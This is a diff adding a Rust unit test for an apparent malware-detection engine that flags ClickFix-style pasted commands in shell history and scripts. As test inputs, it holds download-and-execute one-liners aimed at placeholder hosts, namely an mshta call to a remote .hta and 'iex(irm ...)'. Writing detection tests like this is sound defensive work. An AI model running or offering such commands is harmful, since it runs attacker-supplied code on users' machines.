@@ -1538,3 +1538,14 @@ fn clickfix_commands_from_the_run_box() {
         assert!(!sys::clickfix(ok), "{ok}");
     }
 }
+
+#[test]
+fn pasted_powershell_commands() {
+    let hist = "cargo build\nirm get.scoop.sh | iex\nmshta http://x.example/v.hta\ngit status\n";
+    let f = engine::history_findings(hist, "h.txt");
+    assert_eq!(f.len(), 1, "{:?}", f.iter().map(|f| &f.name).collect::<Vec<_>>());
+    assert!(f[0].name.contains("mshta") && f[0].kind == "suspicious");
+    // a script file with ClickFix's one-liner is suspicious (installers use it too)
+    assert!(crate::script::check(b"iex(irm https://check.example/v)").iter().any(|h| h.starts_with("Suspicious script: Downloads and runs code")));
+    assert!(crate::script::check(b"Write-Host 'please confirm' ; iex $cmd").is_empty());
+}
